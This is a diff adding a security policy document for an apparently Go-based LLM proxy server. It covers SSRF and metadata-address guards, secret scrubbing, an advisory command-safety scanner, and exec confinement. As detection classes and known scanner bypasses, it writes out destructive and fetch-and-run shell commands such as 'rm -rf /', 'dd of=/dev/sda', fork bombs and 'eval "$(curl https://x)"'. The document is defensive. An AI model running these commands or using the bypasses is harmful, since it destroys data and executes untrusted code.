@@ -1,0 +1,351 @@
+# Security
+
+Status: **P1 live (2026-12-05).** This document describes the security posture
+of the live P1 server - the HTTP routes and CLI bearer auth, the TOML
+configuration loader and secret resolution, the upstream driver, and structured
+logging - on top of the P0 protocol core. The admin UI, persistence, metrics,
+and the web-tool HTTP transport are later phases and are marked as such.
+
+## Trust model
+
+| Party | Trust | What it can affect |
+|---|---|---|
+| Operator | Trusted | Owns the config file, secret references, model endpoints, and (later) the database. Can point an endpoint anywhere; can run the binary. |
+| Admin user | Trusted, but remotely reachable (P3) | A future web session, protected by Argon2id, a session cookie, and CSRF. Can edit config, run playground turns, and spend upstream tokens on any catalog model. |
+| CLI client | Untrusted | Sends `messages`, `context`, `config`, `invocation_id`, and `session_id`. Decoding is strict on message shapes and lenient on optional config, matching the reference. |
+| LLM upstream | Semi-trusted | Sees the prompt, tools, and conversation. Error bodies and statuses are operator-only detail; they never reach the client. |
+| Web-tool APIs | Semi-trusted | Brave and Firecrawl responses are shaped and wrapped as untrusted external content before the model sees them. |
+| Network | Untrusted | Only operator-configured model endpoints and the two fixed web-tool hosts are dialed. |
+
+The server never executes commands supplied by users or models. Client-side
+tools are client-side by protocol design: the server emits `tool_call`, the CLI
+executes, and a later request returns `tool_result`.
+
+## Security-deviation register (status at P1)
+
+The full rationale lives in the blueprint section 3.13. This is the public
+summary.
+
+| ID | Deviation | Status |
+|---|---|---|
+| DEV-1 | Hardened safety scanner: detection fires on the dangerous construct, no tier-one keyword gate, no weakening opt-out. | **Implemented (P0-06).** |
+| DEV-2 | Per-model base URLs resolving to link-local or cloud-metadata addresses are rejected; loopback and RFC1918 stay allowed. | **Implemented in endpoint validation (P0-18/P1-01).** Boot errors are live, and the dial-time guard (P1-12, ADR 0009) re-checks every connection; the Responses adapter inherits it in P2-01. |
+| DEV-3 | Admin `POST /login` bodies capped at 4 KiB. | Planned, P3-03/P3-04. |
+| DEV-4 | One shared credential scrubber for logs, inspector, dashboard, and the config-editor warning feed. | **Implemented for the live path (P1-09/P1-05).** The logger and inspector-payload paths share one scrubber; the dashboard and config-editor legs land with P3-05/P3-06/P3-07. |
+| DEV-5 | Client-supplied identifiers (`invocation_id`, User-Agent version token) are single-line-escaped before logging or inspection. | **Implemented (P1-03/P1-09/P1-05).** The log fields and the inspector `RequestReceived` payload are sanitized and length-capped; the raw values stay available for upstream use. |
+| DEV-6 | Web-tool input caps: `query` <= 2,048 bytes, `url` <= 8,192 bytes; over-limit inputs become error tool results with no outbound call. | **Implemented (P0-20).** |
+
+## Safety scanner: advisory only, hardened by default
+
+`internal/domain/safety` is a lexical and structural classifier over command
+strings. It returns a verdict with zero or more `Warning(category, message)`
+values. It never blocks a command, never rewrites a tool call, and has exactly
+one non-test consumer: the `suggest_command` escalation in
+`internal/httpapi/sse`. A flagged suggestion is sent with `danger: "high"` and
+one or more `[Server Warning]` notes appended to `danger_notes`; the client
+still decides what to do.
+
+DEV-1 removes the reference's tier-one keyword gate. The required classes are:
+
+1. Recursive or forced deletion of a critical root (`/`, `/etc`, `/usr`,
+   `/bin`, `/sbin`, `/lib`, `/boot`, `/var`, `/home`, `/dev`, `~`, `$HOME`,
+   bare `*`), including split flags and `--no-preserve-root`.
+2. Recursive `chmod`/`chown` on system roots, including the reference's
+   `chmod -R 777` pattern.
+3. `mkfs`/`dd`/`wipefs`/`shred`/`sgdisk` against block devices.
+4. Remote content piped or process-substituted into a shell or interpreter,
+   including `bash -c '...'` wrapped scripts.
+5. Fork bombs, canonical and named/recursed variants.
+6. Direct writes to whole-disk nodes through redirection or `cp`/`mv`/`rsync`.
+   Partition nodes and `/dev/null`, `/dev/zero`, `/dev/stdout`, `/dev/stderr`,
+   `/dev/random` stay safe.
+
+The scanner's tests are pure: they call Go functions with strings, never shell
+out, never run `sh -c` on corpus input, and never touch real paths or devices.
+The corpus's `rm -rf /`, `dd of=/dev/sda`, and fork bombs are data.
+
+### Known bypass classes (static analysis only)
+
+The scanner is a lexical classifier. A determined adversary can encode harmful
+behavior in a shape the lexer cannot reconstruct. The following residual
+classes are known, documented, and deliberately not all handled. A miss means
+the model's own danger assessment passes through unchanged; nothing is blocked,
+so a miss is not a regression against the reference.
+
+- **Dynamic evaluation**: `eval "$(curl https://x)"` and similar.
+- **Wrapper launchers after a pipe**: `| xargs sh`, `| ssh host sh`,
+  `| su -c sh`, `| sudo -- sh`.
+- **Fetch-then-run**: `curl -o /tmp/f https://x && sh /tmp/f`, where an
+  intervening file write hides the connection between the download and the
+  execution.
+- **Indirection**: variable or environment expansion (`x=/etc; rm -rf $x`),
+  globs (`rm -rf /e*t*`), and ANSI-C quoting (`rm -rf $'/'`), whose runtime
+  value cannot be reconstructed statically.
+
+The guarantees are lexical only. The mitigations are the advisory escalation
+above plus the client's own execution-confirmation UX. Do not report these
+residuals as parity defects.
+
+## SSRF and model-endpoint policy (DEV-2)
+
+goatuin makes outbound requests only to:
+
+- Operator-configured per-model base URLs (and, later, the Responses variant of
+  the same).
+- The two fixed web-tool hosts, `api.search.brave.com` and
+  `api.firecrawl.dev`.
+
+The `web_scrape` target URL is fetched by Firecrawl's service, not by goatuin,
+so the engine never fetches a user- or model-supplied URL. The classical
+"server fetches an arbitrary user URL" SSRF does not exist in v1.
+
+Per-model base URLs are validated when the endpoint options are built
+(`internal/provider/openaiendpoint`, P0-18):
+
+- A literal host IP is classified directly. A hostname is resolved, and every
+  resolved address is checked.
+- Link-local addresses (`169.254.0.0/16`, `fe80::/10`) and the named
+  cloud-metadata endpoints (`169.254.169.254`, `fd00:ec2::254`) are rejected
+  with `endpoint URL "<url>" resolves to a link-local or metadata address,
+  which is not allowed`.
+- Loopback and RFC1918/unique-local addresses remain allowed for local engines
+  (Ollama on `127.0.0.1` or `host.docker.internal`, vLLM on `10.x`).
+
+**Dial-time enforcement (D30, P1-12).** The config-time check is necessary but
+not sufficient: DNS can change between validation and dial. Every upstream model
+request therefore uses the guarded client at
+`internal/provider/transport`, which resolves the host again at dial time,
+rejects the whole answer if any address is link-local, metadata, multicast, or
+unspecified, pins one validated address for the connection, and re-checks the
+address about to be connected in the dialer's `ControlContext` hook. The
+classification covers Alibaba (`100.100.100.200`) and Oracle
+(`192.0.0.192`) metadata addresses in addition to the EC2 family. The client
+does not follow redirects and ignores environment proxies, so neither can
+retarget the connection. Resolution failure, an empty answer, and a mixed
+answer all fail closed. See ADR 0009.
+
+**Residual.** A hostname that does not resolve at validation time still is not
+rejected at boot; its first dial fails closed instead, so the operator sees a
+request-time transport error rather than a boot error. The endpoint is
+operator-owned, so the practical exposure remains a compromised admin session
+or a deliberately hostile config. The guard is per connection rather than a DNS
+cache; repeated dials re-resolve, which is cheap and avoids stale answers.
+
+## Web-tool input caps (DEV-6, implemented)
+
+`internal/webtools` applies two byte caps at the executor entry, before any
+credential lookup and before any transport call:
+
+- **`web_search` query**: 2,048 bytes. An over-limit value returns the error
+  tool result `web_search query exceeds 2048-byte limit`.
+- **`web_scrape` url**: 8,192 bytes. An over-limit value returns the error
+  tool result `web_scrape url exceeds 8192-byte limit`.
+
+The caps count bytes, not runes, so a multibyte string can reach the limit with
+fewer runes. An over-limit input never consults the configured key and never
+calls the transport, so no outbound request is made. The result is an error
+tool result: the turn continues and the model sees the exact message. The P0-20
+tests cover the exact 2,048/8,192-byte boundaries (allowed), one byte over
+(rejected), multibyte rune cases, and a spy transport that fails the test if it
+is called on a breach.
+
+## Secret handling
+
+At P1 configuration is loaded and secrets are resolved at boot or reload, so
+the scrubber and the limits below are live:
+
+- **Config secrets (P1-01).** `api_key`, `brave_api_key`, `firecrawl_api_key`,
+  and `auth_token` may be an inline non-empty string, `{env = "VAR"}`, or
+  `{cmd = {run = "...", args = [...]}}`. The `cmd` form is the only process
+  execution anywhere in the server, lives only in `internal/config/secrets.go`,
+  and is enforced by `make check-exec` and the `internal/buildtest`
+  import-confinement test. Secrets resolve at boot or reload and are cached
+  with the config snapshot.
+- **CLI bearer token (P1-03).** When configured, comparison is constant-time
+  over SHA-256 digests of both sides. Missing or invalid tokens return 401.
+  The token never unlocks admin, and admin cookies never authenticate CLI
+  routes.
+- **Unified credential scrubber (DEV-4, P1-09/P3-05/P3-06/P3-07).** One
+  scrubber redacts the values of credential-shaped header names
+  (`authorization`, `cookie`, `set-cookie`, `x-api-key`, `x-subscription-token`,
+  and any name containing key/token/secret/auth, case-insensitive), every
+  configured secret, and literal-credential heuristic hits discovered at
+  config load or reload. It is shared by slog, the inspector, the dashboard,
+  and the config-editor warning feed.
+- **Client identifier sanitization (DEV-5).** `invocation_id` and the
+  User-Agent version token are single-line-escaped before entering logs or the
+  inspector. Wire acceptance stays lenient; the upstream request keeps the
+  original value.
+- **Admin presentation (P3).** Secrets render only as `set`/`unset`,
+  `env:VAR`, or `cmd:...`; the dashboard redacts all `[request.headers]` values
+  to a name plus set/unset, including values that look like templates. Edited
+  or new inline secrets are rejected by the config editor in favor of
+  env/cmd references.
+- **Login protection (DEV-3, P3-03/P3-04).** `POST /login` bodies are capped at
+  4 KiB before any Argon2id work. A per-(IP, username) failure limit, a per-IP
+  aggregate limit, and a process-wide concurrent-verification cap are part of
+  P3.
+
+## Upstream errors and redaction
+
+At P1 the rule is implemented in the live logging path and the pure layers:
+
+- `ProviderError` carries operator-facing `Detail` values (provider messages,
+  statuses, structural decode summaries). These are for logs and the future
+  inspector only.
+- The loop never puts a provider body or status into a client-visible string.
+  Client `error` events use the fixed message table and a code from the
+  classification table (`llm_rate_limit`, `llm_unavailable`,
+  `generation_failed`, `upstream_error`, `internal_error`).
+- Decoder failure summaries name field paths and expected/found types only;
+  they never include payload text.
+- The P1 logging and redaction tests, and the P1-11/P2-07 end-to-end tests,
+  must keep asserting that upstream bodies never appear in SSE output.
+
+## `/metrics` authentication (future, P2-05)
+
+`GET /metrics` will require an authenticated admin session, **always**,
+including when `auth_token` is unset. The CLI bearer token does not unlock it.
+Unauthenticated requests redirect to the admin login (302). There is no
+`metrics_public` option and no open-by-default mode. The metric families expose
+model names and token volumes, not prompts or conversation content.
+
+This supersedes the earlier "bearer-gated when configured, open otherwise"
+policy; see blueprint OQ-2 and the amended D5.
+
+## Capability status, by phase
+
+| Capability | Status | Phase |
+|---|---|---|
+| HTTP server, routes, CLI bearer auth, health endpoints | **Implemented** | P1-03, P1-10 |
+| TOML config loading, validation, secrets, DEV-2 boot errors | **Implemented** | P1-01 |
+| Live provider driver, timeouts, retries, keepalive, structured logging | **Implemented** | P1-06 to P1-09 |
+| Concise prompt operator key and controller wiring | **Implemented** | P1-01, P1-05 |
+| `/v1/responses` adapter | Not implemented | P2-01, P2-02 |
+| Web-tool registration and executors | **Registration live**; the live HTTP transport is P2-03 | P1-02, P2-03 |
+| `/metrics` | Not implemented | P2-05 |
+| SQLite store, schema, retention | Not implemented | P3-01, P3-02 |
+| Admin auth, dashboard, inspector, config editor, playground, usage charts | Not implemented (inspector payload capture is emitted) | P3-03 to P3-10 |
+| Packaging, compose, images, release binaries | Not implemented | P4-01 to P4-03 |
+
+The P1 server is live: the binary boots from `-config`, loads and validates the
+TOML file, serves the CLI routes with the configured bearer token, drives turns
+through the upstream provider, and emits structured logs. The admin surface,
+database, `/metrics`, and the live web-tool transport are not implemented yet.
+
+## Operational limits (live, P1)
+
+These are recorded so they are not discovered as surprises. Both are live at
+P1.
+
+- Accumulated response text is held in memory for the turn. A per-model
+  `max_tokens` is the operator's control; the README must carry that advice
+  when the server lands.
+- A disconnected client does not abort the upstream turn. The turn drains so
+  usage still accrues, bounded by `timeout_seconds` per attempt (default 300s)
+  and the retry budget. Keepalives keep the connection alive meanwhile, and
+  never reset the 60s upstream-inactivity watchdog.
+
+## Execution-safety policy (D29, blueprint 3.14)
+
+Operator rule: **never execute harmful commands on the development machine.**
+Any dynamic execution of untrusted or destructive input happens only in a
+disposable container. This is the execution-safety complement to D26: D26
+governs what goatuin *says* on the wire; this governs what goatuin - and its
+developers - may ever *execute*.
+
+**Runtime invariant - the server executes nothing that comes from the
+network.** goatuin never executes shell commands supplied by users or models:
+tool execution is client-side by protocol design (the server emits `tool_call`
+events; the CLI executes and returns `tool_result` blocks - sections 3.5/5).
+The only process execution permitted anywhere in the server is the
+operator-configured secret fetch `api_key = { cmd = { run = ..., args = [...] } }`
+(P1-01), executed at boot/reload, confined to exactly one package:
+`internal/config` (the single call site lives in
+`internal/config/secrets.go`). **No other package may
+import `os/exec`** (nor use `syscall.Exec`, `os.StartProcess`, or
+`exec.Command` by any path). The web tools dial two fixed HTTPS hosts; the
+provider adapters dial config-validated endpoints; nothing anywhere spawns a
+process from request-derived, model-derived, or tool-input data.
+
+**Enforcement - a toolchain check, not a review convention.** `make
+check-exec` (also composed into `make lint`, which CI runs via P4-03, and
+implemented as a Go test under `internal/buildtest` so plain `go test ./...`
+fails too): it walks every package's imports and **fails naming the offending
+package** ("package X imports os/exec; process execution is confined to
+internal/config per 3.14/D29 - see docs/BLUEPRINT.md") if anything outside the
+`internal/config` allowlist imports `os/exec`. It also rejects `os/exec` under
+any alias, blank, or dot import, plus `syscall.Exec`, `syscall.ForkExec`,
+`syscall.StartProcess`, `os.StartProcess`, selector-based function values
+(`var f = syscall.ForkExec`), and dot-imported bare calls. One missed review is
+all it takes to turn a "helpful" shell-out into RCE surface; the invariant must
+be mechanical.
+
+**Residual classes (static analysis only).** The check reasons over syntax, not
+dataflow. A forbidden function reached through a struct field, an interface
+method value, reflection, or a raw `syscall.Syscall(SYS_EXECVE)` number is not
+detected. Closing those classes would require whole-program analysis or a
+runtime sandbox, which is disproportionate for a server that has no legitimate
+reason to spawn a process outside the one `cmd` secret fetch. The compensating
+controls are the narrow allowlist (one package and one call site), the runtime
+invariant that nothing request-derived reaches it, and review of any change to
+`internal/config/secrets.go`. The scanner asserts absence of the syntactic
+forms, not the impossibility of execution.
+
+
+**Testing invariant - the safety scanner is a classifier, not a shell.** P0-06's
+scanner is a lexical/structural classifier; its tests call Go functions with
+strings. They never shell out, never run `sh -c` on corpus input (the corpus
+deliberately contains `rm -rf /`, `dd of=/dev/sda`, and fork bombs - **as
+data**), and never touch real paths or devices. P0-06's acceptance pins this.
+
+**Developer dynamic-analysis rule.** If a maintainer must dynamically verify
+something dangerous (e.g. checking a hardened pattern against a real shell), it
+runs **only in a disposable container** meeting ALL of: `--rm`,
+`--network none`, `--read-only`, `--cap-drop=ALL`,
+`--security-opt no-new-privileges`, `--pids-limit 32`, `--memory 64m`,
+`--cpus 0.5`, `--tmpfs /tmp:size=1m`, a non-root user, and no host mounts.
+**Never** `--privileged`, `--pid=host`, or `--network=host`. The exact recipe:
+
+```
+docker run --rm --network none --read-only --cap-drop=ALL \
+  --security-opt no-new-privileges --pids-limit 32 --memory 64m --cpus 0.5 \
+  --tmpfs /tmp:size=1m --user 65534:65534 \
+  <throwaway-image> sh -c '<the snippet under study>'
+```
+
+(nobody-user, no network, no writable filesystem but 1 MiB of tmpfs, 32 pids -
+a fork bomb strangles itself - 64 MiB RAM, half a CPU, destroyed on exit.)
+
+**Documentation ownership (3.12)**: SECURITY.md owns this policy and the
+container recipe (owner: 3.14 + P4-04; `CONTRIBUTING.md`, if present, links to
+it rather than duplicating); SECURITY.md also states that **scanner bypass
+analysis is static only** - the hardened scanner's guarantees are lexical, a
+determined adversary can encode harmful behavior it cannot see, and the
+mitigations are the advisory escalation plus the client's own execution
+confirmation UX (COMPATIBILITY.md cross-links this under the canned-fixture
+coverage label).
+
+## Audit scope
+
+In scope for the P0 review and this document:
+
+- The pure protocol, domain, engine, tool, provider-encoding, and SSE layers.
+- The safety scanner's classification behavior and its advisory-only
+  consumer.
+- Endpoint validation and the DEV-2 rejection.
+- Package-boundary and execution-confinement rules.
+- The fixture and golden oracles as parity evidence.
+
+Out of scope, deferred to later phases or separate work:
+
+- The admin surface, sessions, CSRF, and SQLite (P3).
+- Deployment hardening: TLS termination, container runtime hardening, OS
+  hardening, and network policy (P4 and the operator).
+- Differential testing against the original server, capture from it, or live
+  Brave/Firecrawl API drift.
+- Security of the client's own command execution and confirmation UX.
+
+Report a suspected vulnerability privately to the maintainers rather than in a
+public issue. Do not include live secrets in a report; redact tokens and
+credentials.
